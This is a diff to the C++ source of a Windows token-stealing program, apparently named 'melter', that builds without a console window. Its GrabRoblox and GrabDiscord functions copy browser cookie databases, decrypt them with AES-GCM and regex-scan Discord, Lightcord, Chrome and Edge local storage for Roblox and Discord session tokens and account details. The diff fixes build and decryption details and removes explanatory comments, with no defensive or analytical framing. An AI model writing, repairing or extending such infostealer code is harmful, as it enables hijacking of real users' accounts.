@@ -2,6 +2,9 @@
 // cl /O2 /MT /EHsc melter.cpp /link winhttp.lib bcrypt.lib crypt32.lib shell32.lib advapi32.lib gdi32.lib user32.lib /SUBSYSTEM:WINDOWS
 
 #define WIN32_LEAN_AND_MEAN
+#define _WIN32_WINNT 0x0A00
+#define WINVER 0x0A00
+#define NTDDI_VERSION 0x0A000000
 #define UNICODE
 #define _UNICODE
 #include <windows.h>
@@ -235,6 +238,7 @@ static std::string AesGcmDecrypt(const std::vector<BYTE>& key, const BYTE* nonce
     if (BCryptGenerateSymmetricKey(alg, &k, nullptr, 0, (PUCHAR)key.data(), (ULONG)key.size(), 0) == 0) {
         BCRYPT_AUTHENTICATE_MODE_INFO ai{};
         ai.cbSize = sizeof(ai);
+        ai.dwInfoVersion = 1;
         ai.pbNonce = (PUCHAR)nonce; ai.cbNonce = nlen;
         ai.pbTag = (PUCHAR)tag; ai.cbTag = tlen;
         std::vector<BYTE> buf(clen + 16);
@@ -477,7 +481,6 @@ static void GrabRoblox(Db& db, const std::wstring& base, const std::vector<BYTE>
     std::string out, token;
     std::set<std::string> seen;
 
-    // --- website: browser cookie DB
     std::wstring src = base + L"\\Network\\Cookies";
     if (GetFileAttributesW(src.c_str()) != INVALID_FILE_ATTRIBUTES) {
         std::wstring tmp = SafeCopy(src, L"ck");
@@ -496,7 +499,6 @@ static void GrabRoblox(Db& db, const std::wstring& base, const std::vector<BYTE>
         }
     }
 
-    // --- app: Roblox store package + desktop local storage
     std::regex re(R"(_\|WARNING:-DO-NOT-SHARE-THIS\.--Sharing-this-will-allow-someone-to-log-in-as-you-without-your-password\.[A-Za-z0-9+/=_\-|%\.]{50,1500})");
     auto take = [&](const std::string& t) {
         if (!seen.insert(t).second) return;
@@ -547,12 +549,10 @@ static void GrabDiscord()
              + " | phone " + JsonStr(resp, "phone") + "\r\n[+] " + tok + "\r\n\r\n";
     };
 
-    // --- app
     const wchar_t* apps[] = { L"\\discord\\Local Storage\\leveldb", L"\\discordptb\\Local Storage\\leveldb",
                               L"\\discordcanary\\Local Storage\\leveldb", L"\\Lightcord\\Local Storage\\leveldb" };
     for (auto a : apps) ScanDir(AppData() + a, re, take);
 
-    // --- website (browser local storage)
     std::wstring chrome = LocalAppData() + L"\\Google\\Chrome\\User Data";
     std::wstring edge = LocalAppData() + L"\\Microsoft\\Edge\\User Data";
     ScanDir(chrome + L"\\Default\\Local Storage\\leveldb", re, take);
